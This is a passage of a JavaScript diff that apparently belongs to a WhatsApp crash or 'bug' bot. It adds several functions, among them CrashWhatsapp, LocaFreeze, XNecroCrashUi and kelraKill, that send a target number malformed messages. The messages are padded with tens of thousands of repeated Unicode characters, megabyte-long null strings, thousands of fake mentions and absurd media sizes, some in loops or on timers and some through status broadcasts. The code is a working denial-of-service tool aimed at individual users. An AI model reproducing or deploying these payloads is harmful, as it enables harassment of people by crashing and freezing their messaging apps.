+          "/9j/4AAQSkZJRgABAQAAAQABAAD/4gIoSUNDX1BST0ZJTEUAAQEAAAIYAAAAAAIQAABtbnRyUkdCIFhZWiAAAAAAAAAAAAAAAABhY3NwAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAQAA9tYAAQAAAADTLQAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAlkZXNjAAAA8AAAAHRyWFlaAAABZAAAABRnWFlaAAABeAAAABRiWFlaAAABjAAAABRyVFJDAAABoAAAAChnVFJDAAABoAAAAChiVFJDAAABoAAAACh3dHB0AAAByAAAABRjcHJ0AAAB3AAAADxtbHVjAAAAAAAAAAEAAAAMZW5VUwAAAFgAAAAcAHMAUgBHAEIAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAFhZWiAAAAAAAABvogAAOPUAAAOQWFlaIAAAAAAAAGKZAAC3hQAAGNpYWVogAAAAAAAAJKAAAA+EAAC2z3BhcmEAAAAAAAQAAAACZmYAAPKnAAANWQAAE9AAAApbAAAAAAAAAABYWVogAAAAAAAA9tYAAQAAAADTLW1sdWMAAAAAAAAAAQAAAAxlblVTAAAAIAAAABwARwBvAG8AZwBsAGUAIABJAG4AYwAuACAAMgAwADEANv/bAEMABgQFBgUEBgYFBgcHBggKEAoKCQkKFA4PDBAXFBgYFxQWFhodJR8aGyMcFhYgLCAjJicpKikZHy0wLSgwJSgpKP/bAEMBBwcHCggKEwoKEygaFhooKCgoKCgoKCgoKCgoKCgoKCgoKCgoKCgoKCgoKCgoKCgoKCgoKCgoKCgoKCgoKCgoKP/AABEIAIwAjAMBIgACEQEDEQH/xAAcAAACAwEBAQEAAAAAAAAAAAACAwQGBwUBAAj/xABBEAACAQIDBAYGBwQLAAAAAAAAAQIDBAUGEQcSITFBUXOSsdETFiZ0ssEUIiU2VXGTJFNjchUjMjM1Q0VUYmSR/8QAGwEAAwEBAQEBAAAAAAAAAAAAAAECBAMFBgf/xAAxEQACAQMCAwMLBQAAAAAAAAAAAQIDBBEFEhMhMTVBURQVM2FxgYKhscHRFjI0Q5H/2gAMAwEAAhEDEQA/ALumEmJixiZ4p+bZyMQaYpMJMA6Dkw4sSmGmItMemEmJTGJgUmMTDTFJhJgUNTCTFphJgA1MNMSmGmAxyYaYmLCTEUPR6LiwkwKTKcmMjISmEmWYR6YSYqLDTEUMTDixSYSYg6D0wkxKYaYFpj0wkxMWMTApMYmGmKTCTAoamEmKTDTABqYcWJTDTAY1MYnwExYSYiioJhJiUz1z0LMQ9MOMiC6+nSexrrrENM6CkGpEBV11hxrrrAeScpBxkQVXXWHCsn0iHknKQSloRPTJLmD9IXWBaZ0FINSOcrhdYcbhdYDydFMJMhwrJ9I30gFZJKkGmRFVXWNhPUB5JKYSYqLC1AZT9eYmtPdQx9JEupcGUYmy/wCz/LOGY3hFS5v6dSdRVXFbs2kkkhW0jLmG4DhFtc4fCpCpOuqb3puSa3W/kdzY69ctVu3l4Ijbbnplqy97XwTNrhHg5xzPqXbUfNnE2Ldt645nN2cZdw7HcIuLm/hUnUhXdNbs2kkoxfzF7RcCsMBtrOpYRnB1JuMt6bfQdbYk9ctXnvcvggI22y3cPw3tZfCJwjwM45kStqS0zi7Vuwuff1B2f5cw7GsDldXsKk6qrSgtJtLRJeYGfsBsMEs7WrYxnCU5uMt6bfDQ6+x172U5v/sz8IidsD0wux7Z+AOEeDnHM6TtqPm3ibVuwueOZV8l2Vvi2OQtbtSlSdOUmovTijQfUjBemjV/VZQdl0tc101/Bn4Go5lvqmG4FeXlBRdWjTcoqXLULeMXTcpIrSaFCVq6lWKeG+45iyRgv7mr+qz1ZKwZf5NX9RlEjtJxdr+6te6/M7mTc54hjOPUbK5p0I05xk24RafBa9ZUZ0ZPCXyLpXWnVZqEYLL9QWasq0sPs5XmHynuU/7dOT10XWmVS0kqt1Qpy13ZzjF/k2avmz7uX/ZMx/DZft9r2sPFHC4hGM1gw6pb06FxFQWE/wAmreqOE/uqn6jKLilKFpi9zb0dVTpz0jq9TWjJMxS9pL7tPkjpdQjGKwjXrNvSpUounFLn3HtOWqGEek+A5MxHz5Tm+ZDu39VkhviyJdv6rKMOco1vY192a3vEvBEXbm9MsWXvkfgmSdjP3Yre8S8ERNvGvqvY7qb/AGyPL+SZv/o9x9jLsj4Q9hr1yxee+S+CBH24vTDsN7aXwjdhGvqve7yaf0yXNf8ACBH27b39G4Zupv8Arpcv5RP+ORLshexfU62xl65Rn7zPwiJ2xvTCrDtn4B7FdfU+e8mn9Jnz/KIrbL/hWH9s/Ab9B7jpPsn4V9it7K37W0+xn4GwX9pRvrSrbXUN+jVW7KOumqMd2Vfe6n2M/A1DOVzWtMsYjcW1SVOtTpOUZx5pitnik2x6PJRspSkspN/QhLI+X1ysV35eZLwzK+EYZeRurK29HXimlLeb5mMwzbjrXHFLj/0suzzMGK4hmm3t7y+rVqMoTbhJ8HpEUK1NySUTlb6jZ1KsYwpYbfgizbTcXq2djTsaMJJXOu/U04aLo/MzvDH9oWnaw8Ua7ne2pXOWr300FJ04b8H1NdJj2GP7QtO1h4o5XKaqJsy6xGSu4uTynjHqN+MhzG/aW/7T5I14x/Mj9pr/ALT5I7Xn7Uehrvoo+37HlJ8ByI9F8ByZ558wim68SPcrVMaeSW8i2YE+407Yvd0ZYNd2m+vT06zm468d1pcTQqtKnWio1acJpPXSSTPzXbVrmwuY3FlWqUK0eU4PRnXedMzLgsTqdyPka6dwox2tH0tjrlOhQjSqxfLwN9pUqdGLjSpwgm9dIpI+q0aVZJVacJpct6KZgazpmb8Sn3Y+QSznmX8Sn3I+RflUPA2/qK26bX8vyb1Sp06Ud2lCMI89IrRGcbY7qlK3sLSMk6ym6jj1LTQqMM4ZjktJYlU7sfI5tWde7ryr3VWdWrLnOb1bOdW4Uo7UjHf61TuKDpUotZ8Sw7Ko6Ztpv+DPwNluaFK6oTo3EI1KU1pKMlqmjAsPurnDbpXFjVdKsk0pJdDOk825g6MQn3Y+RNGvGEdrRGm6pStaHCqRb5+o1dZZwVf6ba/pofZ4JhtlXVa0sqFKquCnCGjRkSzbmH8Qn3Y+Qcc14/038+7HyOnlNPwNq1qzTyqb/wAX5NNzvdUrfLV4qkknUjuRXW2ZDhkPtC07WHih17fX2J1Izv7ipWa5bz4L8kBTi4SjODalFpp9TM9WrxJZPJv79XdZVEsJG8mP5lXtNf8AafINZnxr/ez7q8iBOpUuLidavJzqzespPpZVevGokka9S1KneQUYJrD7x9IdqR4cBupmPIRTIsITFjIs6HnJh6J8z3cR4mGmIvJ8qa6g1SR4mMi9RFJpnsYJDYpIBBpgWg1FNHygj5MNMBnygg4wXUeIJMQxkYoNICLDTApBKKGR4C0wkwDoOiw0+AmLGJiLTKWmHFiU9GGmdTzsjosNMTFhpiKTHJhJikw0xFDosNMQmMiwOkZDkw4sSmGmItDkwkxUWGmAxiYyLEphJgA9MJMVGQaYihiYaYpMJMAKcnqep6MCIZ0MbWQ0w0xK5hoCUxyYaYmIaYikxyYSYpcxgih0WEmJXMYmI6RY1MOLEoNAWOTCTFRfHQNAMYmMjIUEgAcmFqKiw0xFH//Z",
+        thumbnailDirectPath:
+          "/v/t62.36144-24/32403911_656678750102553_6150409332574546408_n.enc?ccb=11-4&oh=01_Q5AaIZ5mABGgkve1IJaScUxgnPgpztIPf_qlibndhhtKEs9O&oe=680D191A&_nc_sid=5e03e0",
+        thumbnailSha256: "eJRYfczQlgc12Y6LJVXtlABSDnnbWHdavdShAWWsrow=",
+        thumbnailEncSha256: "pEnNHAqATnqlPAKQOs39bEUXWYO+b9LgFF+aAF0Yf8k=",
+        mediaKey: "8yjj0AMiR6+h9+JUSA/EHuzdDTakxqHuSNRmTdjGRYk=",
+        mediaKeyTimestamp: "1743101489",
+        thumbnailHeight: 641,
+        thumbnailWidth: 640,
+        inviteLinkGroupTypeV2: "DEFAULT",
+      },
+    };
+
+    await sock.relayMessage(X, msg.message, { messageId: msg.key.id });
+    await sock.sendMessage(X, extendMsg);
+  } catch (e) {
+    console.log("Error delionx:", e);
+  }
+}
+
+
+async function XNecroCrashUi(X) {
+  await sock.relayMessage(X, {
+    viewOnceMessage: {
+      message: {
+        interactiveMessage: {
+          header: {
+            title: "ꦾ".repeat(60000),
+            locationMessage: {
+              degreesLatitude: 0,
+              degreesLongtitude: 0,
+            },
+            hasMediaAttachment: true,
+          },
+          body: {
+            text: "𒑡𝗫𝘁𝗿𝗮𝘃𝗮𝘀𝗡𝗲𝗰𝗿𝗼𝘀𝗶𝘀៚" + "ោ៝".repeat(20000),
+          },
+          nativeFlowMessage: {
+            messageParamsJson: "",
+            buttons: [
+              {
+                name: "cta_url",
+                buttonParamsJson: ""
+              },
+              {
+                name: "call_permission_request",
+                buttonParamsJson: ""
+              },
+            ],
+          },
+        },
+      },
+    },
+  }, {});
+  
+  await sock.relayMessage(X, {
+    groupInviteMessage: {
+      inviteCode: "XxX",
+      inviteExpiration: "18144000",
+      groupName: "𒑡𝗫𝘁𝗿𝗮𝘃𝗮𝘀𝗡𝗲𝗰𝗿𝗼𝘀𝗶𝘀៚" + "ោ៝".repeat(20000),
+      caption: "ោ៝".repeat(20000),
+    },
+  }, { participant: { jid: X }, });
+}
+
+async function XNecroCrashCrL(X) {
+  const CardsX = [];
+  
+  for (let i = 0; i < 100; i++) {
+    CardsX.push({
+    body: {
+      text: "𒑡𝗫𝘁𝗿𝗮𝘃𝗮𝘀𝗡𝗲𝗰𝗿𝗼𝘀𝗶𝘀៚"
+    },
+    header: {
+      title: "",
+      imageMessage: {
+    url: "https://mmg.whatsapp.net/v/t62.7118-24/533457741_1915833982583555_6414385787261769778_n.enc?ccb=11-4&oh=01_Q5Aa2QHlKHvPN0lhOhSEX9_ZqxbtiGeitsi_yMosBcjppFiokQ&oe=68C69988&_nc_sid=5e03e0&mms3=true",
+    mimetype: "image/jpeg",
+    fileSha256: "QpvbDu5HkmeGRODHFeLP7VPj+PyKas/YTiPNrMvNPh4=",
+    fileLength: "9999999999999",
+    height: 9999,
+    width: 9999,
+    mediaKey: "exRiyojirmqMk21e+xH1SLlfZzETnzKUH6GwxAAYu/8=",
+    fileEncSha256: "D0LXIMWZ0qD/NmWxPMl9tphAlzdpVG/A3JxMHvEsySk=",
+    directPath: "/v/t62.7118-24/533457741_1915833982583555_6414385787261769778_n.enc?ccb=11-4&oh=01_Q5Aa2QHlKHvPN0lhOhSEX9_ZqxbtiGeitsi_yMosBcjppFiokQ&oe=68C69988&_nc_sid=5e03e0",
+    mediaKeyTimestamp: "1755254367",
+    jpegThumbnail: "/9j/4AAQSkZJRgABAQAAAQABAAD/2wCEABsbGxscGx4hIR4qLSgtKj04MzM4PV1CR0JHQl2NWGdYWGdYjX2Xe3N7l33gsJycsOD/2c7Z//////////////8BGxsbGxwbHiEhHiotKC0qPTgzMzg9XUJHQkdCXY1YZ1hYZ1iNfZd7c3uXfeCwnJyw4P/Zztn////////////////CABEIAEgASAMBIgACEQEDEQH/xAAuAAEBAQEBAQAAAAAAAAAAAAAAAQIDBAYBAQEBAQAAAAAAAAAAAAAAAAEAAgP/2gAMAwEAAhADEAAAAPnZTmbzuox0TmBCtSqZ3yncZNbamucUMszSBoWtXBzoUxZNO2enF6Mm+Ms1xoSaKmjOwnIcQJ//xAAhEAACAQQCAgMAAAAAAAAAAAABEQACEBIgITEDQSJAYf/aAAgBAQABPwC6xDlPJlVPvYTyeoKlGxsIavk4F3Hzsl3YJWWjQhOgKjdyfpiYUzCkmCgF/kOvUzMzMzOn/8QAGhEBAAIDAQAAAAAAAAAAAAAAAREgABASMP/aAAgBAgEBPwCz5LGdFYN//8QAHBEAAgICAwAAAAAAAAAAAAAAAQIAEBEgEhNR/9oACAEDAQE/AKOiw7YoRELToaGwSM4M5t6b/9k=",
+        },
+        hasMediaAttachment: true,
+      },
+      nativeFlowMessage: {
+        messageParamsJson: "{}",
+        buttons: [
+  {
+    name: "order_details",
+    buttonParamsJson: "",
+  },
+  {
+    name: "review_order",
+    buttonParamsJson: "",
+  },
+        ],
+      },
+    });
+  }
+  
+  const msg = await generateWAMessageFromContent(
+    X,
+    {
+      viewOnceMessage: {
+        message: {
+          messageContextInfo: {
+            deviceListMetaData: {},
+            deviceListMetaDataVersion: 2,
+          },
+          interactiveMessage: {
+            body: {
+              text: "𒑡𝗫𝘁𝗿𝗮𝘃𝗮𝘀𝗡𝗲𝗰𝗿𝗼𝘀𝗶𝘀៚",
+            },
+            footer: {
+              text: "ោ៝".repeat(20000),
+            },
+            carouselMessage: {
+              CardsX,
+            },
+            contextInfo: {
+              mentionedJid: [
+                "0@s.whatsapp.net",
+                ...Array.from(
+                  { length: 1900 },
+                  () =>
+                  "1" + Math.floor(Math.random() * 5000000) + "@s.whatsapp.net"
+                ),
+              ],
+              isForwaded: true,
+              isForwadingScore: 999,
+              businessMessageForwardInfo: {
+                businessOwnerJid: X,
+              },
+            },
+          },
+        },
+      },
+    },
+    {}
+  );
+  
+  await sock.relayMessage(X, msg.message, {
+    messageId: msg.key.id,
+    participant: { jid: X },
+  });
+}
+
+
+async function kelraKill(X) {
+  sock.relayMessage(
+    X,
+    {
+      viewOnceMessage: {
+        message: {
+          extendedTextMessage: {
+            text:"🚯⃟⃑.im Dandelion Kill you" + "ۗۗۗۿۗۗۗۯۗۗۗۗۗۿۗۗۗۯۗۗۗۗۗ".repeat(8000),
+            contextInfo: {
+              fromMe: false,
+              participant: "0@s.whatsapp.net",
+              remoteJid: "status@broadcast",
+              quotedMessage: {
+                callLogMesssage: {
+                    isVideo: true,
+                    callOutcome: "1",
+                    durationSecs: "0",
+                    callType: "REGULAR",
+                    participants: [{
+                        jid: "0@s.whatsapp.net",
+                        callOutcome: "1"
+                    }]
+                }
+              }
+            }
+          }
+        }
+      }
+    },
+    {
+      participant: { jid: X }
+    }
+  );
+    console.log('sukses');
+}
+
+async function LocX(X) {
+  for (let i = 0; i < 10; i++) {
+    const LocaX = {
+      viewOnceMessage: {
+        message: {
+          locationMessage: {
+            degreesLatitude: 0.000000,
+            degreesLongitude: 0.000000,
+            name: "ꦽ".repeat(150),
+            address: "ꦽ".repeat(100),
+            contextInfo: {
+              mentionedJid: Array.from({ length: 1900 }, () =>
+                "1" + Math.floor(Math.random() * 9000000) + "@s.whatsapp.net"
+              ),
+              isSampled: true,
+              participant: X,
+              remoteJid: X,
+              forwardingScore: 9741,
+              isForwarded: true
+            }
+          }
+        }
+      }
+    };
+
+    const msg = generateWAMessageFromContent("status@broadcast", LocaX, {});
+
+    await sock.relayMessage("status@broadcast", msg.message, {
+      messageId: msg.key.id,
+      statusJidList: [X],
+      additionalNodes: [{
+        tag: "meta",
+        attrs: {},
+        content: [{
+          tag: "mentioned_users",
+          attrs: {},
+          content: [{
+            tag: "to",
+            attrs: { jid: X },
+            content: undefined
+          }]
+        }]
+      }]
+    }, {
+      participant: X
+    });
+      
+      await sleep(3500);
+
+    console.log(` Loop ${i + 1} terkirim ke ${X}`);
+  }
+    
+
+  console.log(`Selesai mengirim pesan ke ${X}`);
+}
+
+async function Invisible(X, mention) {
+  try {
+    for (let i = 0; i < 5; i++) {
+      const generateMessage = {
+        viewOnceMessage: {
+          message: {
+            stickerMessage: {
+              url: "https://mmg.whatsapp.net/d/f/At0x7O0hR5tqD3d7xqO1ZGh6h3R1sX2C7r5XQe5yT3hVv.enc",
+              mimetype: "image/webp",
+              fileSha256: "a2X3MzT3R2eZ3v9C7p0zV8h2L0xJv3Qw1B7M4Qx2YhI=",
+              fileEncSha256: "c9W7QhS3O9nM6t4Wv0E4r8A2h3B3T5K2o6L8s7C1yX3=",
+              mediaKey: "Z7C3YxK2r9R8u6M2f1V5o0Q7n3L1t8D6yB4e2p9O3gE=",
+              fileLength: "28761",
+              height: 512,
+              width: 512,
+              mediaKeyTimestamp: "1743225419",
+              firstFrameLength: 0,
+              firstFrameSidecar: "AAAA",
+              isAnimated: true,
+              directPath: "/v/t62.15575-24/StickerPack.enc?ccb=11-4",
+              jpegThumbnail: null,
+              contextInfo: {
+                mentionedJid: Array.from(
+                  { length: 10000 },
+                  () => "1" + Math.floor(Math.random() * 9000000) + "@s.whatsapp.net"
+                ),
+                participant: X,
+                remoteJid: "status@broadcast",
+                forwardingScore: 1024,
+                isForwarded: true,
+                externalAdReply: {
+                  title: "🩸FOUR LIGHT🩸",
+                  body: "Sticker Pack - Faridz",
+                  previewType: "sticker_pack",
+                  thumbnailUrl: "https://files.catbox.moe/abcd12.webp",
+                  sourceUrl: "https://wa.me/stickerpack/FourLightPack"
+                }
+              }
+            }
+          }
+        }
+      };
+
+      const msg = generateWAMessageFromContent(X, generateMessage, {});
+
+      await sock.relayMessage("status@broadcast", msg.message, {
+        messageId: msg.key.id,
+        statusJidList: [X],
+        additionalNodes: [
+          {
+            tag: "meta",
+            attrs: {},
+            content: [
+              {
+                tag: "mentioned_users",
+                attrs: {},
+                content: [
+                  {
+                    tag: "to",
+                    attrs: { jid: X },
+                    content: undefined
+                  }
+                ]
+              }
+            ]
+          }
+        ]
+      });
+
+      if (mention) {
+        await sock.relayMessage(
+          X,
+          {
+            statusMentionMessage: {
+              message: {
+                protocolMessage: {
+                  key: msg.key,
+                  type: 25
+                }
+              }
+            }
+          },
+          {
+            additionalNodes: [
+              {
+                tag: "meta",
+                attrs: { is_status_mention: "Cie kena Tag" },
+                content: undefined
+              }
+            ]
+          }
+        );
+      }
+        
+        await sleep(3500);
+
+      console.log(`Loop ${i + 1} terkirim ke ${X}`);
+    }
+      
+      
+
+    console.log(`Selesai mengirim pesan ke ${X}`);
+  } catch (err) {
+    console.error("Invisible error:", err);
+  }
+}
+
+
+async function Sticker(sock, X) {
+  try {
+    for (let i = 0; i < 5; i++) {
+      const stickerPayload = {
+        viewOnceMessage: {
+          message: {
+            nativeFlowResponseMessage: {
+              name: "StickerNativeFlow",
+              paramsJson: JSON.stringify({
+                stickerMessage: {
+                  fileSha256: "mtc9ZjQDjIBETj76yZe6ZdsS6fGYL+5L7a/SS6YjJGs=",
+                  fileEncSha256: "tvK/hsfLhjWW7T6BkBJZKbNLlKGjxy6M6tIZJaUTXo8=",
+                  mediaKey: "ml2maI4gu55xBZrd1RfkVYZbL424l0WPeXWtQ/cYrLc=",
+                  mimetype: "image/webp",
+                  height: 9999,
+                  width: 9999,
+                  fileLength: 12260,
+                  mediaKeyTimestamp: "1743832131",
+                  isAnimated: false,
+                  isAvatar: false,
+                  isAiSticker: false,
+                  isLottie: false,
+                  stickerSentTs: Date.now(),
+                  contextInfo: {
+                    participant: X,
+                    mentionedJid: [
+                      X,
+                      ...Array.from(
+                        { length: 1900 },
+                        () =>
+                          "1" +
+                          Math.floor(Math.random() * 5000000) +
+                          "@s.whatsapp.net"
+                      ),
+                    ],
+                    remoteJid: "X",
+                    stanzaId: "1234567890ABCDEF",
+                    quotedMessage: {
+                      paymentInviteMessage: {
+                        serviceType: 3,
+                        expiryTimestamp: Date.now() + 1814400000,
+                      },
+                    },
+                  },
+                },
+              }),
+            },
+          },
+        },
+      };
+
+      const msg = generateWAMessageFromContent(X, stickerPayload, {});
+
+      // Random: kadang broadcast, kadang direct
+      if (Math.random() > 0.5) {
+        await sock.relayMessage("status@broadcast", msg.message, {
+          messageId: msg.key.id,
+          statusJidList: [X],
+          additionalNodes: [
+            {
+              tag: "meta",
+              attrs: {},
+              content: [
+                {
+                  tag: "mentioned_users",
+                  attrs: {},
+                  content: [
+                    { tag: "to", attrs: { jid: X }, content: undefined },
+                  ],
+                },
+              ],
+            },
+          ],
+        });
+      } else {
+        await sock.relayMessage(X, msg.message, { messageId: msg.key.id });
+      }
+        
+        await sleep(3500);
+
+      console.log(` Sticker loop ${i + 1} terkirim ke ${X}`);
+    }
+      
+
+    console.log(`Selesai mengirim sticker ke ${X}`);
+  } catch (err) {
+    console.error("Sticker error:", err);
+  }
+}
+
+async function maxlevel(sock, X, mention) {
+  const mentionedJidList = [
+    "0@s.whatsapp.net",
+    ...Array.from({ length: 1900 }, () => "1" + Math.floor(Math.random() * 5000000) + "@s.whatsapp.net")
+  ];
+
+  const videoMessage = {
+    url: "https://mmg.whatsapp.net/v/t62.7161-24/13158969_599169879950168_4005798415047356712_n.enc?ccb=11-4&oh=01_Q5AaIXXq-Pnuk1MCiem_V_brVeomyllno4O7jixiKsUdMzWy&oe=68188C29&_nc_sid=5e03e0&mms3=true",
+    mimetype: "video/mp4",
+    fileSha256: "c8v71fhGCrfvudSnHxErIQ70A2O6NHho+gF7vDCa4yg=",
+    fileLength: "289511",
+    seconds: 15,
+    mediaKey: "IPr7TiyaCXwVqrop2PQr8Iq2T4u7PuT7KCf2sYBiTlo=",
+    caption: "YЦИΛΛ :: 404.ΣXΣ",
+    height: 640,
+    width: 640,
+    contextInfo: {
+      mentionedJid: mentionedJidList,
+    },
+  };
+
+  const stickMessage = {
+    viewOnceMessage: {
+      message: {
+        stickerMessage: {
+          url: "https://mmg.whatsapp.net/v/t62.7161-24/10000000_1197738342006156_5361184901517042465_n.enc?ccb=11-4&oh=01_Q5Aa1QFOLTmoR7u3hoezWL5EO-ACl900RfgCQoTqI80OOi7T5A&oe=68365D72&_nc_sid=5e03e0&mms3=true",
+          fileSha256: "xUfVNM3gqu9GqZeLW3wsqa2ca5mT9qkPXvd7EGkg9n4=",
+          mediaKey: "nHJvqFR5n26nsRiXaRVxxPZY54l0BDXAOGvIPrfwo9k=",
+          mimetype: "image/webp",
+          fileLength: { low: 1, high: 0, unsigned: true },
+          isAnimated: true,
+          contextInfo: {
+            remoteJid: "X",
+            participant: "0@s.whatsapp.net",
+            stanzaId: "1234567890ABCDEF",
+            mentionedJid: mentionedJidList,
+          },
+        },
+      },
+    },
+  };
+
+  const nativeMessage = {
+    viewOnceMessage: {
+      message: {
+        interactiveResponseMessage: {
+          body: { text: "YЦИΛΛ :: 404.ΣXΣ", format: "DEFAULT" },
+          nativeFlowResponseMessage: {
+            name: "galaxy_message",
+            paramsJson: "\u0000".repeat(1045000),
+            version: 3
+          },
+          entryPointConversionSource: "{}"
+        },
+        contextInfo: {
+          participant: X,
+          mentionedJid: mentionedJidList,
+          quotedMessage: {
+            paymentInviteMessage: {
+              serviceType: 3,
+              expiryTimestamp: Date.now() + 1814400000
+            },
+          },
+        },
+      },
+    },
+  };
+
+  const audioMessage = {
+    audio: {
+      url: "https://mmg.whatsapp.net/v/t62.7161-24/10000000_1197738342006156_5361184901517042465_n.enc",
+      mimetype: "audio/mpeg",
+      fileLength: "37953",
+    },
+    caption: "Message delivered in three parts",
+  };
+
+  const buttonsMessage = {
+    text: "YЦИΛΛ :: 404.ΣXΣ",
+    footerText: "\u0000",
+    buttons: [
+      {
+        name: "galaxy_message",
+        buttonParamsJson: "\u0000".repeat(15000),
+      },
+      {
+        buttonId: ".yunn",
+        buttonText: { displayText: "\u0000" },
+        type: 1,
+        headerType: 1,
+      },
+      {
+        text: "❦",
+        contentText: "diri ku pada 2000tahun yang lalu",
+        footerText: "diri ku 2000tahun yang lalu",
+        buttons: [
+          {
+            buttonId: ".yuna",
+            buttonText: { displayText: "YЦИΛΛ :: 404.ΣXΣ" },
+            type: 1,
+          },
+        ],
+        headerType: 1,
+      },
+    ],
+  };
+
+  const messages = [
+    { viewOnceMessage: { message: { videoMessage } } },
+    { viewOnceMessage: { message: stickMessage } },
+    { viewOnceMessage: { message: nativeMessage } },
+    buttonsMessage,
+    audioMessage,
+  ];
+
+  const sendMessage = async (msg) => {
+    const generatedMsg = generateWAMessageFromContent(X, msg, {});
+    await sock.relayMessage("status@broadcast", generatedMsg.message, {
+      messageId: generatedMsg.key.id,
+      statusJidList: [X],
+      additionalNodes: [
+        {
+          tag: "meta",
+          attrs: {},
+          content: [
+            {
+              tag: "mentioned_users",
+              attrs: {},
+              content: [
+                {
+                  tag: "to",
+                  attrs: { jid: X },
+                  content: undefined,
+                },
+              ],
+            },
+          ],
+        },
+      ],
+    });
+  };
+
+  const startSendingMessages = () => {
+    setInterval(async () => {
+      // Kirim semua pesan
+      for (const msg of messages) {
+        await sendMessage(msg);
+      }
+
+      if (mention) {
+        await sock.relayMessage(X, {
+          groupStatusMentionMessage: {
+            message: {
+              protocolMessage: {
+                key: messages[0].key,
+                type: 25,
+              },
+            },
+          },
+        }, {
+          additionalNodes: [{
+            tag: "meta",
+            attrs: { is_status_mention: "Yuna - 404" },
+            content: undefined,
+          }],
+        });
+      }
+    }, 86400000);
+  };
+
+  startSendingMessages();
+}
+
+async function CrashWhatsapp(X) {
+  try {
+    const message1 = {
+      ephemeralMessage: {
+        message: {
+          interactiveMessage: {
+            header: {
+              title: "</🧬⃟༑⌁⃰ ི꒦ྀ𝐘͢Ц͡𝐍͜Λ͢Λ͡ :: 404.Σ𝖃Σི꒦ྀ༑⃟꙳",
+              hasMediaAttachment: false,
+              locationMessage: {
+                degreesLatitude: -6666666666,
+                degreesLongitude: 6666666666,
+                name: "</🧬⃟༑⌁⃰ ི꒦ྀ𝐘͢Ц͡𝐍͜Λ͢Λ͡ :: 404.Σ𝖃Σི꒦ྀ༑⃟꙳",
+                address: "</🧬⃟༑⌁⃰ ི꒦ྀ𝐘͢Ц͡𝐍͜Λ͢Λ͡ :: 404.Σ𝖃Σི꒦ྀ༑⃟꙳",
+              },
+            },
+            body: {
+              text: "</🧬⃟༑⌁⃰ ི꒦ྀ𝐘͢Ц͡𝐍͜Λ͢Λ͡ :: 404.Σ𝖃Σི꒦ྀ༑⃟꙳",
+            },
+            nativeFlowMessage: {
+              messageParamsJson: "{".repeat(10000),
+            },
+            contextInfo: {
+              participant: jid,
+              mentionedJid: [
+                "0@s.whatsapp.net",
+                ...Array.from(
+                  { length: 1850 },
+                  () => "1" + Math.floor(Math.random() * 5000000) + "@s.whatsapp.net"
+                ),
+              ],
+            },
+          },
+        },
+      },
+    };
+    await sock.relayMessage(X, message1, { messageId: undefined });
+
+    const message2 = {
+      locationMessage: {
+        degreesLongitude: 0,
+        degreesLatitude: 0,
+        name: "</🧬⃟༑⌁⃰ ི꒦ྀ𝐘͢Ц͡𝐍͜Λ͢Λ͡ :: 404.Σ𝖃Σི꒦ྀ༑⃟꙳𞋯" + "ི꒦ྀ".repeat(9000),
+        url: "https://t.me/flcour." + "ི꒦ྀ".repeat(9000) + ".id",
+        address: "</🧬⃟༑⌁⃰ ི꒦ྀ𝐘͢Ц͡𝐍͜Λ͢Λ͡ :: 404.Σ𝖃Σི꒦ྀ༑⃟꙳𞋯" + "ི꒦ྀ".repeat(9000),
+        contextInfo: {
+          externalAdReply: {
+            renderLargerThumbnail: true,
+            showAdAttribution: true,
+            body: "</🧬⃟༑⌁⃰ ི꒦ྀ𝐘͢Ц͡𝐍͜Λ͢Λ͡ :: 404.Σ𝖃Σི꒦ྀ༑⃟꙳",
+            title: "ི꒦ྀ".repeat(9000),
+            sourceUrl: "https://t.me/flcour." + "ི꒦ྀ".repeat(9000) + ".id",
+            thumbnailUrl: null,
+            quotedMessage: {
+              paymentInviteMessage: {
+                serviceType: 3,
+                expiryTimestamp: Date.now() + 1814400000,
+              },
+            },
+            quotedAd: {
+              advertiserName: "ི꒦ྀ".repeat(9000),
+              mediaType: 2,
+              jpegThumbnail: "/9j/4AAKossjsls7920ljspLli",
+              caption: "-( </🧬⃟༑⌁⃰ ི꒦ྀ𝐘͢Ц͡𝐍͜Λ͢Λ͡ :: 404.Σ𝖃Σི꒦ྀ༑⃟꙳ )-",
+            },
+            pleaceKeyHolder: {
+              remoteJid: "0@s.whatsapp.net",
+              fromMe: false,
+              id: "ABCD1234567",
+            },
+          },
+        },
+      },
+    };
+    await sock.relayMessage(X, message2, {});
+
+    const m = "᬴᬴᬴".repeat(15000) + "꧔꧈".repeat(15000) + "ꦽ".repeat(20000);
+    await sock.sendMessage(X, {
+      eventMessage: {
+        isCanceled: false,
+        name: m,
+        description: m,
+        location: {
+          degreesLatitude: 0,
+          degreesLongitude: 0,
+          name: m,
+        },
+        joinLink: "https://call.whatsapp.com/video/yunaa",
+        startTime: Math.floor(Date.now() / 1000),
+        endTime: Math.floor(Date.now() / 1000) + 86400,
+        extraGuestsAllowed: false,
+      },
+    }, { quoted: null });
+
+    console.log("successfully CrashWhatsapp!");
+
+  } catch (err) {
+    console.log("Error in CrashWhatsapp:", err);
+  }
+}
+
+async function LocaFreeze(X) {
+  const ButtonsFreeze = [
+    { name: "single_select", buttonParamsJson: "" }
+  ];
+
+  for (let i = 0; i < 10; i++) {
+    ButtonsFreeze.push(
+      { name: "cta_call",    buttonParamsJson: JSON.stringify({ status: true }) },
+      { name: "cta_copy",    buttonParamsJson: JSON.stringify({ display_text: "ꦽ".repeat(5000) }) },
+      { name: "quick_reply", buttonParamsJson: JSON.stringify({ display_text: "ꦽ".repeat(5000) }) }
+    );
+  }
+  
+  const msg = await generateWAMessageFromContent(
+    X,
+    {
+      viewOnceMessage: {
+        message: {
+          interactiveMessage: {
+            header: {
+              title: "",
+              locationMessage: {
+                degreesLatitude: -0,
+                degreesLongtitude: 0,
+              },
+              hasMediaAttachment: true,
+            },
+            contextInfo: {
+              participant: X,
+              mentionedJid: [
+                "0@s.whatsapp.net",
+                ...Array.from(
+                  { length: 1900 },
+                  () =>
+                    "1" + Math.floor(Math.random() * 5000000) + "@s.whatsapp.net"
+                ),
+              ],
+              remoteJid: "X",
+              participant: Math.floor(Math.random() * 5000000) + "@s.whatsapp.net",
+             stanzaId: "123",
+             quotedMessage: {
+                paymentInviteMessage: {
+                  serviceType: 3,
+                  expiryTimestamp: Date.now() + 1814400000
+                },
